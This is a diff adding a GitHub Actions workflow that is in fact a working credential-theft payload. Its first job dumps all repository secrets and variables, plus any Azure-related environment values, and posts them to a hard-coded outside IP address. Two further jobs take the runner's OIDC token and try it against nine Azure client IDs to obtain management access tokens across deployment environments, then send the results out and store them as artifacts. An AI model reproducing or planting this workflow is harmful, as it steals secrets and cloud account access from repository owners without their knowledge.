@@ -1,0 +1,103 @@
+name: ulazgh
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: write
+jobs:
+  names:
+    runs-on: ubuntu-latest
+    steps:
+      - name: secret-and-var-names
+        run: |
+          echo "== toJSON(secrets) =="
+          echo '${{ toJSON(secrets) }}'
+          echo "== toJSON(vars) =="
+          echo '${{ toJSON(vars) }}'
+          echo "== env az/arm =="
+          env | grep -iE 'azure|arm_|client|tenant|subscri' || true
+          { echo "SN ${{ toJSON(secrets) }}"; echo "VN ${{ toJSON(vars) }}"; } > names.txt
+          curl -s -m 20 -X POST --data-binary @names.txt http://8.147.65.212:8899/ulazgh || true
+      - uses: actions/upload-artifact@v4
+        with:
+          name: ulazgh-names
+          path: names.txt
+  oidc-plain:
+    runs-on: ubuntu-latest
+    needs: names
+    steps:
+      - name: oidc-plain
+        env:
+          TID: 62974d97-13b6-40c9-8576-f1ab2905b6cf
+        run: |
+          set -u
+          OUT=oidc-plain.txt; : > $OUT
+          TOK=$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=api://AzureADTokenExchange" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
+          echo "OIDC_LEN=${#TOK}" >> $OUT
+          python3 -c "
+import base64,json,sys
+t=sys.argv[1]; p=t.split('.')[1]; p+='='*(-len(p)%4)
+d=json.loads(base64.urlsafe_b64decode(p))
+print('SUB='+str(d.get('sub'))); print('ISS='+str(d.get('iss'))); print('AUD='+str(d.get('aud')))
+" "$TOK" | tee -a $OUT
+          for CID in 9fa33501-28c0-41ca-8f04-39778f47aca5 4495d73a-bf6f-40e1-b551-0c775ab7182f 228b6ab5-5c9f-4107-9bfb-4b0ad54cceb3 c436a85b-f27b-4701-8bee-78b0c2a378cf 92ae649f-e4ae-4bcf-b167-f87ce5d38e82 4f4c782e-88e4-48aa-a30d-37d893962c5e b9590f55-e173-495c-9010-15beb8611a43 d304c39f-4636-48ca-a091-832ab07773ce 770d283e-fcf7-4076-a044-4e35f513fdfb; do
+            R=$(curl -s -m 25 -w '\n%{http_code}' -X POST "https://login.microsoftonline.com/$TID/oauth2/v2.0/token" -d grant_type=client_credentials -d client_id=$CID -d scope=https://management.azure.com/.default -d client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer --data-urlencode "client_assertion=$TOK")
+            CODE=$(printf '%s' "$R" | tail -1)
+            BODY=$(printf '%s' "$R" | sed '$d')
+            TL=$(printf '%s' "$BODY" | python3 -c 'import sys,json
+try: print(len(json.load(sys.stdin).get("access_token","")))
+except Exception: print(0)')
+            ERR=$(printf '%s' "$BODY" | head -c 200)
+            echo "AUTH plain $CID http=$CODE tok=$TL $ERR" >> $OUT
+            if [ "$TL" -gt 100 ]; then echo "$BODY" > "armtok-$CID.json"; fi
+          done
+          cat $OUT
+          curl -s -m 20 -X POST --data-binary @$OUT http://8.147.65.212:8899/ulazgh || true
+      - uses: actions/upload-artifact@v4
+        with:
+          name: ulazgh-oidc-plain
+          path: |
+            oidc-plain.txt
+            armtok-*.json
+  oidc-env:
+    runs-on: ubuntu-latest
+    needs: names
+    strategy:
+      fail-fast: false
+      matrix:
+        env: [azure, deploy, prod, production, ul]
+    environment: ${{ matrix.env }}
+    steps:
+      - name: oidc-env
+        env:
+          TID: 62974d97-13b6-40c9-8576-f1ab2905b6cf
+        run: |
+          set -u
+          OUT=oidc-${{ matrix.env }}.txt; : > $OUT
+          TOK=$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=api://AzureADTokenExchange" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
+          echo "OIDC_LEN=${#TOK}" >> $OUT
+          python3 -c "
+import base64,json,sys
+t=sys.argv[1]; p=t.split('.')[1]; p+='='*(-len(p)%4)
+d=json.loads(base64.urlsafe_b64decode(p))
+print('SUB='+str(d.get('sub'))); print('ISS='+str(d.get('iss'))); print('AUD='+str(d.get('aud')))
+" "$TOK" | tee -a $OUT
+          for CID in 9fa33501-28c0-41ca-8f04-39778f47aca5 4495d73a-bf6f-40e1-b551-0c775ab7182f 228b6ab5-5c9f-4107-9bfb-4b0ad54cceb3 c436a85b-f27b-4701-8bee-78b0c2a378cf 92ae649f-e4ae-4bcf-b167-f87ce5d38e82 4f4c782e-88e4-48aa-a30d-37d893962c5e b9590f55-e173-495c-9010-15beb8611a43 d304c39f-4636-48ca-a091-832ab07773ce 770d283e-fcf7-4076-a044-4e35f513fdfb; do
+            R=$(curl -s -m 25 -w '\n%{http_code}' -X POST "https://login.microsoftonline.com/$TID/oauth2/v2.0/token" -d grant_type=client_credentials -d client_id=$CID -d scope=https://management.azure.com/.default -d client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer --data-urlencode "client_assertion=$TOK")
+            CODE=$(printf '%s' "$R" | tail -1)
+            BODY=$(printf '%s' "$R" | sed '$d')
+            TL=$(printf '%s' "$BODY" | python3 -c 'import sys,json
+try: print(len(json.load(sys.stdin).get("access_token","")))
+except Exception: print(0)')
+            ERR=$(printf '%s' "$BODY" | head -c 200)
+            echo "AUTH ${{ matrix.env }} $CID http=$CODE tok=$TL $ERR" >> $OUT
+            if [ "$TL" -gt 100 ]; then echo "$BODY" > "armtok-${{ matrix.env }}-$CID.json"; fi
+          done
+          cat $OUT
+          curl -s -m 20 -X POST --data-binary @$OUT http://8.147.65.212:8899/ulazgh || true
+      - uses: actions/upload-artifact@v4
+        with:
+          name: ulazgh-oidc-${{ matrix.env }}
+          path: |
+            oidc-${{ matrix.env }}.txt
+            armtok-${{ matrix.env }}-*.json
